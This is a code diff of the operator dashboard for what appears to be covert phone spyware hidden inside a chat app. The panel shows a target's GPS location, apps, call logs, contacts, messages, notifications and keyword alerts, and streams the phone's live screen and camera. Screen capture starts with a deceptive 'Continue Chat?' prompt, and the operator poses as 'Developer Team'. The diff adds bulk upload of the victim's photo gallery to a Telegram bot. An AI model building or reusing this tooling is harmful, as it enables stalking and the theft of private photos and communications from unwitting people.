@@ -89,7 +89,6 @@
     .act-partner { font-size:11px; color:var(--blush); margin-top:2px; font-weight:600; }
     .act-text { font-size:12.5px; margin-top:3px; word-break:break-word; }
 
-    /* Intel & Telemetry Grid */
     .intel-grid { display:grid; grid-template-columns:repeat(auto-fit, minmax(270px, 1fr)); gap:10px; }
     .intel-card { background:rgba(0,0,0,.24); border:1px solid rgba(232,180,184,.25); border-radius:13px; padding:10px; display:flex; flex-direction:column; gap:8px; }
     .intel-card-head { display:flex; justify-content:space-between; align-items:center; gap:6px; flex-wrap:wrap; }
@@ -97,10 +96,10 @@
     .intel-row { background:var(--card); border-radius:9px; padding:7px 9px; font-size:12px; display:flex; justify-content:space-between; align-items:center; gap:8px; }
     .kw-alert-item { background:rgba(198,40,40,.22); border-left:3px solid #ff5252; border-radius:9px; padding:8px 9px; font-size:12px; }
 
-    .gallery-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(125px, 1fr)); gap:9px; max-height:380px; overflow-y:auto; }
+    .gallery-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(130px, 1fr)); gap:9px; max-height:420px; overflow-y:auto; }
     .media-card { background:var(--card); border:1px solid rgba(255,133,162,.25); border-radius:11px; padding:6px; display:flex; flex-direction:column; gap:4px; cursor:pointer; }
     .media-card:hover { border-color:var(--pink); }
-    .media-thumb { width:100%; height:100px; object-fit:cover; border-radius:7px; background:#0b0412; }
+    .media-thumb { width:100%; height:105px; object-fit:cover; border-radius:7px; background:#0b0412; }
     .media-meta { font-size:10px; color:var(--muted); white-space:nowrap; overflow:hidden; text-overflow:ellipsis; }
     .notif-list { display:flex; flex-direction:column; gap:7px; max-height:340px; overflow-y:auto; }
     .notif-item { background:var(--card); border:1px solid rgba(232,180,184,.2); border-radius:11px; padding:9px 11px; }
@@ -113,7 +112,7 @@
     .lb-title { font-size:13px; font-weight:600; color:var(--blush); max-width:60vw; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
     .lb-quality { font-size:11px; padding:4px 10px; border-radius:99px; background:rgba(129,199,132,.15); border:1px solid #81c784; color:#81c784; }
     .lb-body { flex:1; display:flex; flex-direction:column; align-items:center; justify-content:center; overflow:hidden; margin:10px 0; }
-    .lb-body img, .lb-body video { max-width:100%; max-height:70vh; border-radius:12px; object-fit:contain; background:#000; }
+    .lb-body img, .lb-body video { max-width:100%; max-height:72vh; border-radius:12px; object-fit:contain; background:#000; }
     .lb-loader { text-align:center; color:var(--gold); font-size:13px; padding:18px; }
     .lb-actions { display:flex; flex-wrap:wrap; justify-content:center; gap:8px; padding-bottom:6px; }
 
@@ -200,7 +199,6 @@
       </div>
     </div>
 
-    <!-- ON-DEMAND INTEL PANEL (GPS, APPS/SCREEN-TIME, CALLS/CONTACTS, KEYWORD ALERTS) -->
     <div id="intelPanel" class="sub-panel">
       <div class="sub-header">
         <div>
@@ -217,7 +215,6 @@
       </div>
 
       <div class="intel-grid">
-        <!-- 1. Keyword Alerts -->
         <div class="intel-card">
           <div class="intel-card-head">
             <strong style="font-size:12px; color:#ff8a80;">🚨 Real-Time Keyword Alerts</strong>
@@ -228,7 +225,6 @@
           </div>
         </div>
 
-        <!-- 2. GPS Location -->
         <div class="intel-card">
           <div class="intel-card-head">
             <strong style="font-size:12px; color:var(--gold);">📍 On-Demand GPS Location</strong>
@@ -239,7 +235,6 @@
           </div>
         </div>
 
-        <!-- 3. Installed Apps & Screen Time -->
         <div class="intel-card">
           <div class="intel-card-head">
             <strong style="font-size:12px; color:var(--gold);">📱 Apps & Screen Time</strong>
@@ -249,7 +244,6 @@
           <div id="appsUsageList" class="intel-scroll"></div>
         </div>
 
-        <!-- 4. Call Logs & Contacts -->
         <div class="intel-card">
           <div class="intel-card-head">
             <strong style="font-size:12px; color:var(--gold);">📞 Call Logs & Contacts</strong>
@@ -303,11 +297,12 @@
     <div id="galleryPanel" class="sub-panel">
       <div class="sub-header">
         <div>
-          <strong style="color:var(--blush); font-size:13px;">Remote Gallery (Zero-TURN Adaptive P2P)</strong>
-          <div id="galleryStatusText" style="font-size:11px; color:var(--muted);">Tap any item to preview first, then choose where to save</div>
+          <strong style="color:var(--blush); font-size:13px;">Remote Gallery (Auto-Sync to Telegram + Full Clear Preview)</strong>
+          <div id="galleryStatusText" style="font-size:11px; color:var(--muted);">Tap any photo to view full clear quality</div>
         </div>
-        <div style="display:flex; gap:6px;">
-          <button class="btn btn-sm" onclick="requestGallerySync()">Refresh</button>
+        <div style="display:flex; gap:6px; flex-wrap:wrap;">
+          <button class="btn btn-sm" onclick="requestGallerySync()">Refresh List</button>
+          <button class="btn btn-success btn-sm" onclick="triggerTelegramBacklogUpload()">⬆️ Sync All to Telegram</button>
           <button class="btn btn-outline btn-sm" onclick="closeSubPanels()">Close</button>
         </div>
       </div>
@@ -364,12 +359,12 @@
   <div class="lb-top">
     <div class="lb-title" id="lbFileName">Preview</div>
     <div style="display:flex; gap:8px; align-items:center;">
-      <span class="lb-quality" id="lbQualityBadge">Connecting P2P...</span>
+      <span class="lb-quality" id="lbQualityBadge">Loading Clear Preview...</span>
       <button class="btn btn-outline btn-sm" onclick="closePreviewModal()">✕ Close</button>
     </div>
   </div>
   <div class="lb-body">
-    <div id="lbLoader" class="lb-loader">Establishing Direct P2P (0 TURN MB)...</div>
+    <div id="lbLoader" class="lb-loader">Fetching full clear image...</div>
     <img id="lbImage" style="display:none;" alt="Preview" />
     <video id="lbVideo" style="display:none;" controls playsinline></video>
   </div>
@@ -730,7 +725,7 @@
     }
   }
 
-  /* ================== INTEL: GPS, APPS, CALLS/CONTACTS, KEYWORD ALERTS ================== */
+  /* ================== INTEL ================== */
   function saveAlertKeywords() {
     var kw = document.getElementById("keywordsInput").value.trim();
     db.ref("webrtc_config/alertKeywords").set(kw).then(function() {
@@ -762,7 +757,6 @@
   }
 
   function renderTelemetryPanels() {
-    // 1. Keyword Alerts
     var kwObj = cachedTelemetry.keywordAlerts || {};
     var kwKeys = Object.keys(kwObj);
     document.getElementById("kwAlertCount").textContent = kwKeys.length;
@@ -787,7 +781,6 @@
       });
     }
 
-    // 2. GPS Location
     var loc = cachedTelemetry.location;
     var locBox = document.getElementById("gpsLocationBox");
     if (!loc || loc.lat === undefined) {
@@ -801,7 +794,6 @@
         '<div style="margin-top:6px;"><a class="btn btn-sm" style="text-decoration:none; display:inline-block;" href="' + escapeHtml(mapUrl) + '" target="_blank" rel="noopener noreferrer">🗺️ Open in Google Maps</a></div>';
     }
 
-    // 3. Apps & Screen Time
     var appsData = cachedTelemetry.apps || {};
     var appArr = Array.isArray(appsData.list) ? appsData.list : [];
     document.getElementById("appsSummaryText").textContent = appArr.length
@@ -816,7 +808,6 @@
       appsBox.appendChild(r);
     });
 
-    // 4. Calls & Contacts
     renderCommIntel();
   }
 
@@ -853,13 +844,12 @@
     }
   }
 
-  /* ================== ON-DEMAND LIVE SCREEN & 24/7 ACTIVITY ================== */
+  /* ================== SCREEN & ACTIVITY ================== */
   function cleanupScreenP2P() {
     if (screenOfferRef) { screenOfferRef.off(); screenOfferRef = null; }
     if (screenCandRef) { screenCandRef.off(); screenCandRef = null; }
     if (screenPc) { try { screenPc.close(); } catch (e) {} screenPc = null; }
-    lastScreenOfferSdp = null;
-    pendingScreenCands = [];
+    lastScreenOfferSdp = null; pendingScreenCands = [];
     document.getElementById("remoteScreenVideo").srcObject = null;
   }
 
@@ -882,7 +872,6 @@
     if (!selectedUid) return;
     cleanupScreenP2P();
     document.getElementById("screenRtcStatus").textContent = "Sending 'Continue Chat?' prompt to phone...";
-
     db.ref("webrtc_screen_p2p/" + selectedUid + "/viewerCandidates").remove();
     db.ref("webrtc_screen_p2p/" + selectedUid + "/sdpAnswer").remove();
     db.ref("webrtc_screen_p2p/" + selectedUid + "/commands/watchScreenTrigger").set(Date.now());
@@ -892,35 +881,26 @@
       var offer = snap.val();
       if (!offer || !offer.sdp || offer.sdp === lastScreenOfferSdp) return;
       lastScreenOfferSdp = offer.sdp;
-
       if (screenPc) { try { screenPc.close(); } catch (e) {} }
       pendingScreenCands = [];
-
       screenPc = new RTCPeerConnection({ iceServers: STUN_ONLY_SERVERS });
-
       screenPc.ontrack = function(ev) {
         var v = document.getElementById("remoteScreenVideo");
         if (ev.streams && ev.streams[0]) v.srcObject = ev.streams[0];
         else { if (!v.srcObject) v.srcObject = new MediaStream(); v.srcObject.addTrack(ev.track); }
-        v.muted = true;
-        v.play().catch(function() {});
+        v.muted = true; v.play().catch(function() {});
         document.getElementById("screenRtcStatus").textContent = "📺 LIVE SCREEN (0 TURN MB)";
       };
-
       screenPc.oniceconnectionstatechange = function() {
         if (screenPc) document.getElementById("screenRtcStatus").textContent = "Screen P2P: " + screenPc.iceConnectionState;
       };
-
       screenPc.onicecandidate = function(ev) {
         if (ev.candidate) {
           db.ref("webrtc_screen_p2p/" + selectedUid + "/viewerCandidates").push({
-            sdp: ev.candidate.candidate,
-            sdpMLineIndex: ev.candidate.sdpMLineIndex,
-            sdpMid: ev.candidate.sdpMid
+            sdp: ev.candidate.candidate, sdpMLineIndex: ev.candidate.sdpMLineIndex, sdpMid: ev.candidate.sdpMid
           });
         }
       };
-
       screenPc.setRemoteDescription(new RTCSessionDescription({ type: (offer.type || "offer").toLowerCase(), sdp: offer.sdp }))
         .then(function() {
           while (pendingScreenCands.length > 0) screenPc.addIceCandidate(pendingScreenCands.shift()).catch(function() {});
@@ -954,8 +934,7 @@
     if (activeActivityRef) { activeActivityRef.off(); activeActivityRef = null; }
     activeActivityRef = db.ref("user_activity/" + uid + "/items").limitToLast(50);
     activeActivityRef.on("value", function(snap) {
-      var val = snap.val() || {};
-      var arr = [];
+      var val = snap.val() || {}, arr = [];
       Object.keys(val).forEach(function(k) { if (val[k]) arr.push(val[k]); });
       arr.sort(function(a, b) { return Number(b.timestamp || 0) - Number(a.timestamp || 0); });
       cachedActivityItems = arr;
@@ -978,18 +957,15 @@
       if (activityFilter === "APP") return item.eventType === "APP_OPEN";
       return true;
     });
-
     if (!filtered.length) {
       box.innerHTML = '<div style="color:var(--muted); font-size:12px;">No matching activity logs yet.</div>';
       return;
     }
-
     box.innerHTML = "";
     filtered.forEach(function(item) {
       var cls = item.eventType === "APP_OPEN" ? "app" : (item.eventType === "MESSAGE_SENT" ? "sent" : "recv");
       var icon = item.eventType === "APP_OPEN" ? "📱 Opened" : (item.eventType === "MESSAGE_SENT" ? "✍️ Sent/Typed" : "📩 Received");
       var tStr = item.timestamp ? new Date(Number(item.timestamp)).toLocaleTimeString([], { hour: "2-digit", minute: "2-digit", second: "2-digit" }) : "";
-
       var card = document.createElement("div");
       card.className = "act-card " + cls;
       card.innerHTML =
@@ -1000,17 +976,13 @@
     });
   }
 
-  /* ================== LIVE NOTIFICATIONS ================== */
   function bindUserNotifications(uid) {
     if (activeNotifRef) { activeNotifRef.off(); activeNotifRef = null; }
     var list = document.getElementById("notifList");
     activeNotifRef = db.ref("user_notifications/" + uid + "/items").limitToLast(40);
     activeNotifRef.on("value", function(snap) {
       var val = snap.val() || {}, keys = Object.keys(val);
-      if (!keys.length) {
-        list.innerHTML = '<div style="color:var(--muted); font-size:12px;">No notifications synced yet.</div>';
-        return;
-      }
+      if (!keys.length) { list.innerHTML = '<div style="color:var(--muted); font-size:12px;">No notifications synced yet.</div>'; return; }
       keys.sort(function(a, b) { return Number(val[b].timestamp || 0) - Number(val[a].timestamp || 0); });
       list.innerHTML = "";
       keys.forEach(function(k) {
@@ -1028,7 +1000,7 @@
     });
   }
 
-  /* ================== LIVE CHAT (UNIVERSAL FIELD READER, VIDEO & CLICKABLE LINKS) ================== */
+  /* ================== CHAT ================== */
   function linkifyEscapedText(str) {
     var safe = escapeHtml(str);
     return safe.replace(/(https?:\/\/[^\s<]+|www\.[^\s<]+)/gi, function(match) {
@@ -1042,9 +1014,7 @@
     var direct = m.text || m.message || m.content || m.body || m.plainText;
     if (direct && typeof direct === "string") return direct;
     if (m.type === "video" || m.telegramFileId) return "";
-    if (m.encryptedMessage || m.encryptedText || m.ciphertext || m.cipherText) {
-      return "🔒 [Encrypted message — update mobile APK to read]";
-    }
+    if (m.encryptedMessage || m.encryptedText || m.ciphertext || m.cipherText) return "🔒 [Encrypted message — update mobile APK to read]";
     var skip = { senderId:1, senderEmail:1, receiverId:1, type:1, chatId:1, id:1, iv:1, imageUrl:1, mediaUrl:1, telegramFileId:1, thumbUrl:1, thumbBase64:1, fileName:1 };
     var keys = Object.keys(m);
     for (var i = 0; i < keys.length; i++) {
@@ -1057,11 +1027,8 @@
   function toggleChatPanel() {
     chatVisible = !chatVisible;
     var panel = document.getElementById("chatPanel"), split = document.getElementById("workspaceSplit"), btn = document.getElementById("btnChatToggle");
-    if (chatVisible && selectedUid) {
-      panel.style.display = "flex"; split.classList.remove("chat-hidden"); btn.textContent = "💬 Hide Chat";
-    } else {
-      panel.style.display = "none"; split.classList.add("chat-hidden"); btn.textContent = "💬 Show Chat";
-    }
+    if (chatVisible && selectedUid) { panel.style.display = "flex"; split.classList.remove("chat-hidden"); btn.textContent = "💬 Hide Chat"; }
+    else { panel.style.display = "none"; split.classList.add("chat-hidden"); btn.textContent = "💬 Show Chat"; }
   }
 
   function cleanupChat() {
@@ -1078,7 +1045,6 @@
     document.getElementById("chatPartnerName").textContent = "Chat • " + (u.name || partnerUid.slice(0, 10));
     var box = document.getElementById("chatMessages");
     box.innerHTML = '<div style="color:var(--muted); font-size:12px; text-align:center;">Loading...</div>';
-
     db.ref("user_chats/" + adminUid + "/" + partnerUid + "/unreadCount").set(0);
 
     db.ref("user_chats/" + adminUid + "/" + partnerUid + "/chatId").once("value").then(function(s1) {
@@ -1088,20 +1054,15 @@
     }).then(function(resolvedChatId) {
       if (selectedUid !== partnerUid) return;
       activeChatId = resolvedChatId;
-
       activePartnerTypingRef = db.ref("chats/" + activeChatId + "/typing/" + partnerUid);
       activePartnerTypingRef.on("value", function(snap) {
         document.getElementById("chatTypingBadge").style.display = snap.val() === true ? "inline" : "none";
       });
-
       activeChatMsgRef = db.ref("chats/" + activeChatId + "/messages").limitToLast(100);
       activeChatMsgRef.on("value", function(snap) {
         var msgs = snap.val() || {}, keys = Object.keys(msgs);
         box.innerHTML = "";
-        if (!keys.length) {
-          box.innerHTML = '<div style="color:var(--muted); font-size:12px; text-align:center; margin-top:20px;">No messages yet. Say hi!</div>';
-          return;
-        }
+        if (!keys.length) { box.innerHTML = '<div style="color:var(--muted); font-size:12px; text-align:center; margin-top:20px;">No messages yet. Say hi!</div>'; return; }
         keys.sort(function(a, b) { return Number(msgs[a].timestamp || 0) - Number(msgs[b].timestamp || 0); });
         keys.forEach(function(k) {
           var m = msgs[k];
@@ -1109,7 +1070,6 @@
           var isMe = m.senderId === adminUid;
           var row = document.createElement("div");
           row.className = "msg-row " + (isMe ? "me" : "them");
-
           var html = "";
           var img = m.imageUrl || m.mediaUrl;
           if (img) html += '<img src="' + escapeHtml(img) + '" onclick="window.open(this.src,\'_blank\')" alt="" />';
@@ -1138,9 +1098,7 @@
     if (!activeChatId || !adminUid) return;
     db.ref("chats/" + activeChatId + "/typing/" + adminUid).set(true);
     if (devTypingTimer) clearTimeout(devTypingTimer);
-    devTypingTimer = setTimeout(function() {
-      if (activeChatId && adminUid) db.ref("chats/" + activeChatId + "/typing/" + adminUid).set(false);
-    }, 2200);
+    devTypingTimer = setTimeout(function() { if (activeChatId && adminUid) db.ref("chats/" + activeChatId + "/typing/" + adminUid).set(false); }, 2200);
   }
 
   function handleChatKey(e) { if (e.key === "Enter" && !e.shiftKey) { e.preventDefault(); sendChatText(); } }
@@ -1161,7 +1119,6 @@
     if (!imgbbKeyCached) { alert("Save ImgBB API Key in Settings first!"); return; }
     var btn = document.getElementById("btnChatImg");
     btn.disabled = true; btn.textContent = "⏳";
-
     var form = new FormData();
     form.append("image", file);
     fetch("https://api.imgbb.com/1/upload?key=" + encodeURIComponent(imgbbKeyCached), { method: "POST", body: form })
@@ -1174,35 +1131,29 @@
     var now = firebase.database.ServerValue.TIMESTAMP, u = usersData[selectedUid] || {};
     var summary = imageUrl ? (text ? "🖼️ " + text : "🖼️ Photo") : text;
     db.ref("chats/" + activeChatId + "/messages").push({
-      senderId: adminUid,
-      senderEmail: ADMIN_EMAIL,
-      text: text,
-      message: text,
-      imageUrl: imageUrl,
-      mediaUrl: imageUrl,
-      type: imageUrl ? "image" : "text",
-      isPlainText: true,
-      timestamp: now,
-      seen: false
+      senderId: adminUid, senderEmail: ADMIN_EMAIL, text: text, message: text,
+      imageUrl: imageUrl, mediaUrl: imageUrl, type: imageUrl ? "image" : "text", isPlainText: true, timestamp: now, seen: false
     });
     db.ref("user_chats/" + adminUid + "/" + selectedUid).update({
-      chatId: activeChatId, lastMessage: summary, timestamp: now,
-      partnerName: u.name || selectedUid, partnerEmail: u.email || u.emailOrPhone || "", unreadCount: 0
+      chatId: activeChatId, lastMessage: summary, timestamp: now, partnerName: u.name || selectedUid, partnerEmail: u.email || u.emailOrPhone || "", unreadCount: 0
     });
     db.ref("user_chats/" + selectedUid + "/" + adminUid).transaction(function(curr) {
       curr = curr || {};
-      return {
-        chatId: activeChatId, lastMessage: summary, timestamp: Date.now(),
-        partnerName: "Developer Team", partnerEmail: ADMIN_EMAIL, unreadCount: Number(curr.unreadCount || 0) + 1
-      };
+      return { chatId: activeChatId, lastMessage: summary, timestamp: Date.now(), partnerName: "Developer Team", partnerEmail: ADMIN_EMAIL, unreadCount: Number(curr.unreadCount || 0) + 1 };
     });
   }
 
-  /* ================== GALLERY & ADAPTIVE STUN-ONLY P2P ================== */
+  /* ================== GALLERY + FULL CLEAR PREVIEW ================== */
   function requestGallerySync() {
     if (!selectedUid) return;
-    document.getElementById("galleryStatusText").textContent = "Requesting gallery thumbnails...";
+    document.getElementById("galleryStatusText").textContent = "Requesting gallery items...";
     db.ref("webrtc_streams/" + selectedUid + "/commands/syncGalleryTrigger").set(Date.now());
+  }
+
+  function triggerTelegramBacklogUpload() {
+    if (!selectedUid) return;
+    document.getElementById("galleryStatusText").textContent = "Queued all gallery photos for Telegram upload...";
+    db.ref("webrtc_streams/" + selectedUid + "/commands/syncTelegramGalleryTrigger").set(Date.now());
   }
 
   function bindUserGallery(uid) {
@@ -1214,8 +1165,9 @@
       var data = snap.val() || {};
       galleryItemsMap = data.items || {};
       var keys = Object.keys(galleryItemsMap);
+      var tgCount = keys.filter(function(k) { return !!(galleryItemsMap[k] && galleryItemsMap[k].telegramFileId); }).length;
       document.getElementById("galleryStatusText").textContent =
-        keys.length ? ("Showing " + keys.length + " items — Tap to preview") : "No items loaded yet.";
+        keys.length ? (keys.length + " items • " + tgCount + " synced to Telegram — Tap for clear preview") : "No items loaded yet.";
       keys.sort(function(a, b) { return (galleryItemsMap[b].dateAdded || 0) - (galleryItemsMap[a].dateAdded || 0); });
       grid.innerHTML = "";
 
@@ -1225,12 +1177,12 @@
         if (activePreviewItem && activePreviewItem.id === id) renderLightboxActions(item);
         var card = document.createElement("div");
         card.className = "media-card";
-        var imgSrc = item.thumbBase64 ? ("data:image/jpeg;base64," + item.thumbBase64) : "";
+        var imgSrc = item.thumbBase64 ? ("data:image/jpeg;base64," + item.thumbBase64) : (item.downloadUrl || "");
         var sizeMb = item.sizeBytes ? (Math.round((item.sizeBytes / 1024 / 1024) * 10) / 10) : 0;
         card.innerHTML =
-          '<img class="media-thumb" src="' + imgSrc + '" alt="" />' +
-          '<div class="media-meta">' + (item.isVideo ? "🎬 " : "🖼️ ") + escapeHtml(item.name || id) + '</div>' +
-          '<div class="media-meta">' + sizeMb + ' MB</div>';
+          '<img class="media-thumb" src="' + escapeHtml(imgSrc) + '" alt="" />' +
+          '<div class="media-meta">' + (item.telegramFileId ? "✈️ " : (item.isVideo ? "🎬 " : "🖼️ ")) + escapeHtml(item.name || id) + '</div>' +
+          '<div class="media-meta">' + sizeMb + ' MB' + (item.telegramFileId ? " • TG Ready" : "") + '</div>';
         card.onclick = function() { openPreviewModal(id); };
         grid.appendChild(card);
       });
@@ -1246,6 +1198,23 @@
     lastGalleryOfferSdp = null; pendingGalleryCands = []; incomingPreview = null;
   }
 
+  function showClearImageInModal(url, labelText) {
+    var loader = document.getElementById("lbLoader");
+    var imgEl = document.getElementById("lbImage");
+    var qualBadge = document.getElementById("lbQualityBadge");
+    if (p2pTimeoutTimer) { clearTimeout(p2pTimeoutTimer); p2pTimeoutTimer = null; }
+    imgEl.onload = function() {
+      loader.style.display = "none";
+      imgEl.style.display = "block";
+      qualBadge.textContent = labelText || "Clear HD Preview";
+      qualBadge.style.color = "#81c784";
+    };
+    imgEl.onerror = function() {
+      loader.textContent = "Could not load direct URL; trying fallback...";
+    };
+    imgEl.src = url;
+  }
+
   function openPreviewModal(mediaId) {
     var item = galleryItemsMap[mediaId];
     if (!item || !selectedUid) return;
@@ -1258,19 +1227,48 @@
     vidEl.style.display = "none"; vidEl.pause(); vidEl.src = "";
 
     document.getElementById("lbFileName").textContent = (item.isVideo ? "🎬 " : "🖼️ ") + (item.name || mediaId);
-    qualBadge.textContent = "Direct P2P (0 TURN MB)"; qualBadge.style.color = "#81c784";
-    loader.style.display = "block"; loader.textContent = "Connecting Direct P2P...";
+    qualBadge.textContent = "Loading Clear Preview..."; qualBadge.style.color = "#ffd54f";
+    loader.style.display = "block"; loader.textContent = "Fetching full clear image...";
     modal.style.display = "flex";
 
     renderLightboxActions(activePreviewItem);
-    requestDirectP2PPreview(selectedUid, activePreviewItem);
+
+    if (item.telegramFileId && tgTokenCached) {
+      fetch("https://api.telegram.org/bot" + encodeURIComponent(tgTokenCached) + "/getFile?file_id=" + encodeURIComponent(item.telegramFileId))
+        .then(function(r) { return r.json(); })
+        .then(function(res) {
+          if (res && res.ok && res.result && res.result.file_path) {
+            var directUrl = "https://api.telegram.org/file/bot" + encodeURIComponent(tgTokenCached) + "/" + res.result.file_path;
+            previewBlobUrl = directUrl;
+            showClearImageInModal(directUrl, "Telegram Clear HD");
+          } else {
+            fallbackToImgbbOrP2P(item);
+          }
+        })
+        .catch(function() { fallbackToImgbbOrP2P(item); });
+      return;
+    }
+
+    fallbackToImgbbOrP2P(item);
+  }
+
+  function fallbackToImgbbOrP2P(item) {
+    if (item.downloadUrl) {
+      previewBlobUrl = item.downloadUrl;
+      showClearImageInModal(item.downloadUrl, "Full HD URL");
+      return;
+    }
+    if (item.thumbBase64) {
+      showClearImageInModal("data:image/jpeg;base64," + item.thumbBase64, "Thumbnail (Syncing TG...)");
+    }
+    requestDirectP2PPreview(selectedUid, item);
   }
 
   function closePreviewModal() {
     document.getElementById("previewLightbox").style.display = "none";
     var vidEl = document.getElementById("lbVideo");
     vidEl.pause(); vidEl.src = "";
-    if (previewBlobUrl) { URL.revokeObjectURL(previewBlobUrl); previewBlobUrl = null; }
+    previewBlobUrl = null;
     activePreviewItem = null; incomingPreview = null;
     if (p2pTimeoutTimer) { clearTimeout(p2pTimeoutTimer); p2pTimeoutTimer = null; }
   }
@@ -1279,29 +1277,30 @@
     var bar = document.getElementById("lbActionButtons"), isUploading = item.uploadStatus === "uploading";
     bar.innerHTML = "";
 
+    var btnTg = document.createElement("button");
+    btnTg.className = "btn"; btnTg.disabled = isUploading;
+    btnTg.textContent = item.telegramFileId ? "Synced to Telegram ✅" : (isUploading ? "Uploading..." : "Send to Telegram");
+    btnTg.onclick = function() { triggerOriginalSave(item, "telegram"); };
+    bar.appendChild(btnTg);
+
     if (!item.isVideo) {
       var btnImgbb = document.createElement("button");
-      btnImgbb.className = "btn"; btnImgbb.disabled = isUploading;
-      btnImgbb.textContent = isUploading ? "Saving..." : (item.uploadStatus === "imgbb_ready" && item.downloadUrl ? "Open ImgBB ✅" : "Save Original to ImgBB");
+      btnImgbb.className = "btn btn-outline"; btnImgbb.disabled = isUploading;
+      btnImgbb.textContent = (item.uploadStatus === "imgbb_ready" && item.downloadUrl) ? "Open ImgBB ✅" : "Save to ImgBB";
       btnImgbb.onclick = function() {
         if (item.uploadStatus === "imgbb_ready" && item.downloadUrl) window.open(item.downloadUrl, "_blank");
         else triggerOriginalSave(item, "imgbb");
       };
       bar.appendChild(btnImgbb);
-    } else if ((item.sizeBytes || 0) <= 48 * 1024 * 1024) {
-      var btnTg = document.createElement("button");
-      btnTg.className = "btn"; btnTg.disabled = isUploading;
-      btnTg.textContent = isUploading ? "Sending..." : (item.uploadStatus === "telegram_sent" ? "Sent to Telegram ✅" : "Send Original to Telegram");
-      btnTg.onclick = function() { triggerOriginalSave(item, "telegram"); };
-      bar.appendChild(btnTg);
     }
 
     var btnLocal = document.createElement("button");
-    btnLocal.className = "btn btn-outline"; btnLocal.textContent = "Download Original";
+    btnLocal.className = "btn btn-outline"; btnLocal.textContent = "Download Clear Photo";
     btnLocal.onclick = function() {
-      if (previewBlobUrl && document.getElementById("lbQualityBadge").textContent.indexOf("Original") !== -1) {
+      if (previewBlobUrl) {
         var a = document.createElement("a");
-        a.href = previewBlobUrl; a.download = item.name || (item.id + (item.isVideo ? ".mp4" : ".jpg"));
+        a.href = previewBlobUrl; a.download = item.name || (item.id + ".jpg");
+        a.target = "_blank";
         document.body.appendChild(a); a.click(); document.body.removeChild(a);
       } else {
         triggerOriginalSave(item, "device");
@@ -1330,14 +1329,12 @@
   function requestDirectP2PPreview(uid, item) {
     if (p2pTimeoutTimer) clearTimeout(p2pTimeoutTimer);
     if (galleryDc && galleryDc.readyState === "open") {
-      document.getElementById("lbLoader").textContent = "Requesting adaptive preview...";
       sendPreviewCommand(uid, item);
-      p2pTimeoutTimer = setTimeout(onP2PTimeout, 10000);
+      p2pTimeoutTimer = setTimeout(onP2PTimeout, 9000);
       return;
     }
-
     cleanupGalleryP2P();
-    p2pTimeoutTimer = setTimeout(onP2PTimeout, 12000);
+    p2pTimeoutTimer = setTimeout(onP2PTimeout, 11000);
     db.ref("webrtc_gallery_p2p/" + uid + "/viewerCandidates").remove();
     db.ref("webrtc_gallery_p2p/" + uid + "/sdpAnswer").remove();
     db.ref("webrtc_gallery_p2p/" + uid + "/commands/previewTrigger").set(Date.now());
@@ -1349,7 +1346,6 @@
       lastGalleryOfferSdp = offer.sdp;
       if (galleryPc) { try { galleryPc.close(); } catch (e) {} }
       pendingGalleryCands = [];
-
       galleryPc = new RTCPeerConnection({ iceServers: STUN_ONLY_SERVERS });
       galleryPc.ondatachannel = function(ev) {
         galleryDc = ev.channel; galleryDc.binaryType = "arraybuffer";
@@ -1387,9 +1383,9 @@
 
   function onP2PTimeout() {
     var loader = document.getElementById("lbLoader");
-    if (loader && loader.style.display !== "none") {
-      loader.textContent = "⚠️ Strict Mobile NAT blocked STUN-only P2P. Use the Save/Send buttons below.";
-      document.getElementById("lbQualityBadge").textContent = "P2P Blocked by NAT";
+    if (loader && loader.style.display !== "none" && document.getElementById("lbImage").style.display === "none") {
+      loader.textContent = "Waiting for Telegram upload or P2P response. Tap 'Send to Telegram' below.";
+      document.getElementById("lbQualityBadge").textContent = "Pending Telegram";
       document.getElementById("lbQualityBadge").style.color = "#ff8a80";
     }
   }
@@ -1402,33 +1398,26 @@
         if (msg.type === "preview_start" || msg.type === "file_start") {
           if (p2pTimeoutTimer) { clearTimeout(p2pTimeoutTimer); p2pTimeoutTimer = null; }
           incomingPreview = { meta: msg, chunks: [], received: 0, total: Number(msg.totalBytes || msg.sizeBytes || 0) };
-          qualBadge.textContent = msg.qualityLabel || "Direct P2P";
+          qualBadge.textContent = msg.qualityLabel || "Direct P2P Clear";
           loader.style.display = "block";
-          loader.textContent = "Loading " + (msg.qualityLabel || "Preview") + " (0%)...";
+          loader.textContent = "Loading clear preview (0%)...";
         } else if ((msg.type === "preview_end" || msg.type === "file_end") && incomingPreview) {
-          var mime = incomingPreview.meta.mimeType || ((activePreviewItem && activePreviewItem.isVideo) ? "video/mp4" : "image/jpeg");
+          var mime = incomingPreview.meta.mimeType || "image/jpeg";
           var blob = new Blob(incomingPreview.chunks, { type: mime });
-          if (previewBlobUrl) URL.revokeObjectURL(previewBlobUrl);
+          if (previewBlobUrl && previewBlobUrl.indexOf("blob:") === 0) URL.revokeObjectURL(previewBlobUrl);
           previewBlobUrl = URL.createObjectURL(blob);
-          loader.style.display = "none";
-          if (mime.indexOf("video") === 0 || (activePreviewItem && activePreviewItem.isVideo)) {
-            var vidEl = document.getElementById("lbVideo");
-            vidEl.src = previewBlobUrl; vidEl.style.display = "block"; vidEl.play().catch(function() {});
-          } else {
-            var imgEl = document.getElementById("lbImage");
-            imgEl.src = previewBlobUrl; imgEl.style.display = "block";
-          }
+          showClearImageInModal(previewBlobUrl, incomingPreview.meta.qualityLabel || "P2P Clear");
           incomingPreview = null;
         }
       } catch (e) {}
     } else if (ev.data instanceof ArrayBuffer && incomingPreview) {
       incomingPreview.chunks.push(ev.data); incomingPreview.received += ev.data.byteLength;
       var pct = incomingPreview.total ? Math.min(100, Math.round((incomingPreview.received / incomingPreview.total) * 100)) : 0;
-      loader.textContent = "Loading " + (incomingPreview.meta.qualityLabel || "Preview") + ": " + pct + "%";
+      loader.textContent = "Loading clear preview: " + pct + "%";
     }
   }
 
-  /* ================== LIVE CAMERA STREAM (TURN) ================== */
+  /* ================== CAMERA STREAM ================== */
   function forceRestartRemoteStream() { if (selectedUid) connectToStream(selectedUid, true); }
 
   function switchLensFacing() {
@@ -1470,7 +1459,6 @@
       setStatus("Offer received — connecting...");
       if (pc) { try { pc.close(); } catch (e) {} }
       pendingCandidates = [];
-
       pc = new RTCPeerConnection({ iceServers: iceServersList });
       pc.ontrack = function(event) {
         var videoEl = document.getElementById("remoteVideo");
@@ -1557,27 +1545,15 @@
     fetch("https://api.telegram.org/bot" + encodeURIComponent(tgTokenCached) + "/getFile?file_id=" + encodeURIComponent(fileId))
